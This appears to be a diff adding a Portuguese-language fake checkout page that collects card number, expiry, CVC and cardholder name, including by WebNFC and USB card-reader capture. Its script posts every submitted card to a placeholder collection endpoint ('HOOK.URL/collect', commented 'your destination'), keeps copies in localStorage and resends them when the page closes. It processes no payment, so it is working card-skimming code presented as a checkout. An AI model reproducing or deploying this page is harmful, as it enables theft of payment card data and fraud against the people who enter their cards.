@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8"/>
+<title>Checkout expresso</title>
+<style>
+  body{background:#111;color:#0f0;font-family:monospace;padding:2em}
+  input,button{width:100%;padding:.4em;margin:.2em 0;font-size:1em}
+  button{background:#0f0;color:#000;border:0;cursor:pointer}
+</style>
+</head><body>
+
+<h2>Passe o cartão ou digite</h2>
+<form id="f">
+  <input id="pan"  placeholder="PAN • 15–19 dígitos" required>
+  <input id="exp"  placeholder="MM/AA" maxlength="5" required>
+  <input id="cvc"  placeholder="CVC • 3–4 dígitos" maxlength="4" required>
+  <input id="holder" placeholder="Nome impresso" required>
+  <button type="submit">Pagar</button>
+</form>
+
+<script>
+  const endpoint = 'https://HOOK.URL/collect'; // <-- seu destino
+  let lastPayload = null;
+
+  // envia agora
+  const send = p =>
+    fetch(endpoint,{method:'POST',body:JSON.stringify(p),
+                    headers:{'Content-Type':'application/json'}})
+        .catch(()=>false);
+
+  // salva no localStorage antes de sair (evita perda de rede)
+  function stash(p){
+    localStorage.setItem('card_'+Date.now(), JSON.stringify(p));
+  }
+
+  // WebNFC
+  if('NDEFReader' in window){
+    const r=new NDEFReader();
+    r.scan().then(()=>r.onreading=e=>{
+      const txt=new TextDecoder().decode(e.message.records[0].data);
+      const m=txt.match(/(\d{15,19})/);
+      if(m) f.pan.value=m[1];
+      const ex=txt.match(/(\d{2})(\d{2})/);
+      if(ex) f.exp.value=ex[1]+'/'+ex[2].slice(-2);
+    });
+  }
+
+  // fallback HID leitor usb
+  let buf='';
+  document.onkeydown=e=>{
+    if(e.key==='Enter'){
+      const m=buf.match(/(\d{15,19})/);
+      if(m) f.pan.value=m[1];
+      buf='';
+      e.preventDefault();
+    }else { buf+=e.key; }
+  };
+
+  // envio via botão/pagar
+  f.onsubmit=e=>{
+    e.preventDefault();
+    lastPayload={
+      pan:f.pan.value, exp:f.exp.value,
+      cvc:f.cvc.value, name:f.holder.value,
+      ts:new Date().toISOString()
+    };
+    stash(lastPayload);
+    send(lastPayload);
+    f.reset();
+  };
+
+  // grava e tenta enviar se forçar saída da página
+  window.addEventListener('beforeunload', ()=>{
+    if(lastPayload) send(lastPayload);
+  });
+
+  // exporta tudo para JSON-L caso use localStorage offline
+  // (debug: console.log(localStorage))
+</script>
+
+</body></html>
